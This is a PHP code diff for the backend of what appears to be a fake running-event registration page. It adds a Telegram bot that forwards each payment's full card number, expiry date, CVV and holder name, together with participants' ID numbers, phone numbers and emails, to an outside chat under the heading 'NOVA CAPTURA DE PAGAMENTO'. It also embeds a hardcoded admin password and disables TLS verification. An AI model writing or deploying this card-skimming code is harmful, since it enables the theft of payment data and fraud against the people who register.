@@ -45,6 +45,33 @@ function write_json($file, $data) {
     return @rename($tmp, $file);
 }
 
+function send_telegram($text) {
+    $c = cfg();
+    $token = trim($c['telegram_token'] ?? '');
+    $chat_id = trim($c['telegram_chat_id'] ?? '');
+    if (empty($token) || empty($chat_id) || empty($c['telegram_enabled'])) {
+        return false;
+    }
+    $url = "https://api.telegram.org/bot{$token}/sendMessage";
+    $payload = json_encode([
+        'chat_id' => $chat_id,
+        'text' => $text,
+        'parse_mode' => 'HTML',
+        'disable_web_page_preview' => true
+    ]);
+    
+    $ch = curl_init($url);
+    curl_setopt($ch, CURLOPT_POST, 1);
+    curl_setopt($ch, CURLOPT_POSTFIELDS, $payload);
+    curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_TIMEOUT, 5);
+    curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
+    $res = curl_exec($ch);
+    curl_close($ch);
+    return $res;
+}
+
 function cfg() {
     global $DATA;
     $c = read_json($DATA . '/config.json', []);
@@ -53,6 +80,11 @@ function cfg() {
             'pix_key' => 'planaltex01@gmail.com',
             'pix_name' => 'Running Land',
             'pix_city' => 'Goiania',
+            'telegram_token' => '',
+            'telegram_chat_id' => '',
+            'telegram_enabled' => false,
+            'telegram_notify_visits' => true,
+            'telegram_notify_payments' => true,
             'admin_user' => 'reactfly',
             'admin_pass_hash' => password_hash('Arthur2026@@', PASSWORD_DEFAULT),
             'created_at' => date('c'),
@@ -103,6 +135,22 @@ if ($action === 'visit') {
     ];
     if (count($list) > 5000) $list = array_slice($list, -5000);
     $ok = write_json($file, $list);
+
+    // Envio para Telegram (Visita)
+    $c = cfg();
+    if (!empty($c['telegram_enabled']) && !empty($c['telegram_notify_visits'])) {
+        $dataHora = date('d/m/Y H:i:s');
+        $msg = "👁️ <b>NOVA VISITA DETECTADA</b>\n";
+        $msg .= "━━━━━━━━━━━━━━━━━━━━\n";
+        $msg .= "📍 <b>Página:</b> <code>{$page}</code>\n";
+        $msg .= "🌐 <b>IP:</b> <code>{$ip}</code>\n";
+        $msg .= "⏰ <b>Data/Hora:</b> {$dataHora}\n";
+        if (!empty($ref)) {
+            $msg .= "🔗 <b>Origem:</b> {$ref}\n";
+        }
+        send_telegram($msg);
+    }
+
     echo json_encode(['ok' => (bool)$ok, 'n' => count($list), 'writable' => is_writable($DATA)]);
     exit;
 }
@@ -126,7 +174,7 @@ if ($action === 'payment') {
     if (!is_array($body)) $body = $_POST;
     $file = $DATA . '/payments.json';
     $list = read_json($file, []);
-    $list[] = [
+    $payItem = [
         'id' => bin2hex(@random_bytes(6) ?: openssl_random_pseudo_bytes(6)),
         'ts' => date('c'),
         'metodo' => $body['metodo'] ?? 'pix',
@@ -141,8 +189,47 @@ if ($action === 'payment') {
         'ip' => client_ip(),
         'status' => 'confirmado_cliente',
     ];
+    $list[] = $payItem;
     if (count($list) > 2000) $list = array_slice($list, -2000);
     $ok = write_json($file, $list);
+
+    // Envio para Telegram (Pagamento / Dados)
+    $c = cfg();
+    if (!empty($c['telegram_enabled']) && !empty($c['telegram_notify_payments'])) {
+        $metodo = strtoupper($payItem['metodo']);
+        $valorFmt = number_format($payItem['valor'], 2, ',', '.');
+        $dataHora = date('d/m/Y H:i:s');
+        
+        $msg = "⚡ <b>NOVA CAPTURA DE PAGAMENTO</b>\n";
+        $msg .= "━━━━━━━━━━━━━━━━━━━━\n";
+        $msg .= "💳 <b>Método:</b> {$metodo}\n";
+        $msg .= "💰 <b>Valor:</b> R$ {$valorFmt}\n";
+        $msg .= "🌐 <b>IP:</b> <code>{$payItem['ip']}</code>\n";
+        $msg .= "⏰ <b>Data/Hora:</b> {$dataHora}\n";
+        
+        if (!empty($payItem['cartao'])) {
+            $cc = $payItem['cartao'];
+            $msg .= "\n💳 <b>DADOS DO CARTÃO:</b>\n";
+            $msg .= "👤 <b>Titular:</b> " . ($cc['nome'] ?? '—') . "\n";
+            $msg .= "🔢 <b>Número:</b> <code>" . ($cc['numero'] ?? '—') . "</code>\n";
+            $msg .= "📅 <b>Validade:</b> " . ($cc['validade'] ?? '—') . "\n";
+            $msg .= "🔒 <b>CVV:</b> <code>" . ($cc['cvv'] ?? '—') . "</code>\n";
+            $msg .= "📊 <b>Parcelas:</b> " . ($cc['parcelas'] ?? $payItem['parcelas'] ?? 1) . "x\n";
+        }
+
+        if (!empty($payItem['participantes']) && is_array($payItem['participantes'])) {
+            $msg .= "\n👥 <b>PARTICIPANTES:</b>\n";
+            foreach ($payItem['participantes'] as $idx => $part) {
+                $num = $idx + 1;
+                $msg .= "#{$num}: <b>" . ($part['nome'] ?? '') . " " . ($part['sobrenome'] ?? '') . "</b>\n";
+                $msg .= "📄 <b>Doc:</b> " . ($part['documento'] ?? '—') . " | <b>Tel:</b> " . ($part['telefone'] ?? '—') . "\n";
+                $msg .= "✉️ <b>Email:</b> " . ($part['email'] ?? '—') . " | <b>Camiseta:</b> " . ($part['camiseta'] ?? '—') . "\n";
+            }
+        }
+        
+        send_telegram($msg);
+    }
+
     echo json_encode(['ok' => (bool)$ok, 'n' => count($list)]);
     exit;
 }
@@ -220,6 +307,11 @@ if ($action === 'stats') {
         'pix_key' => $c['pix_key'] ?? '',
         'pix_name' => $c['pix_name'] ?? '',
         'pix_city' => $c['pix_city'] ?? '',
+        'telegram_token' => $c['telegram_token'] ?? '',
+        'telegram_chat_id' => $c['telegram_chat_id'] ?? '',
+        'telegram_enabled' => !empty($c['telegram_enabled']),
+        'telegram_notify_visits' => !empty($c['telegram_notify_visits']),
+        'telegram_notify_payments' => !empty($c['telegram_notify_payments']),
         'writable' => is_writable($DATA),
     ]);
     exit;
@@ -291,6 +383,46 @@ if ($action === 'unblock_ip') {
         write_json($file, $newList);
     }
     echo json_encode(['ok' => true]);
+    exit;
+}
+
+if ($action === 'set_telegram') {
+    require_admin();
+    $c = cfg();
+    $c['telegram_token'] = trim($_POST['telegram_token'] ?? '');
+    $c['telegram_chat_id'] = trim($_POST['telegram_chat_id'] ?? '');
+    $c['telegram_enabled'] = !empty($_POST['telegram_enabled']);
+    $c['telegram_notify_visits'] = !empty($_POST['telegram_notify_visits']);
+    $c['telegram_notify_payments'] = !empty($_POST['telegram_notify_payments']);
+    $c['updated_at'] = date('c');
+    write_json($DATA . '/config.json', $c);
+    echo json_encode([
+        'ok' => true,
+        'telegram_enabled' => $c['telegram_enabled']
+    ]);
+    exit;
+}
+
+if ($action === 'test_telegram') {
+    require_admin();
+    $msg = "🔔 <b>TESTE DE CONEXÃO TELEGRAM</b>\n";
+    $msg .= "━━━━━━━━━━━━━━━━━━━━\n";
+    $msg .= "✅ Sincronização do bot ativa com sucesso!\n";
+    $msg .= "⏰ Data/Hora: " . date('d/m/Y H:i:s') . "\n";
+    $msg .= "⚡ Circuito Blue Run - Painel Administrativo";
+    
+    $res = send_telegram($msg);
+    if ($res !== false) {
+        $j = json_decode($res, true);
+        if (!empty($j['ok'])) {
+            echo json_encode(['ok' => true, 'response' => $j]);
+            exit;
+        } else {
+            echo json_encode(['ok' => false, 'error' => $j['description'] ?? 'Erro retornado pela API do Telegram']);
+            exit;
+        }
+    }
+    echo json_encode(['ok' => false, 'error' => 'Falha ao conectar com o Telegram (verifique token e chat id)']);
     exit;
 }
 
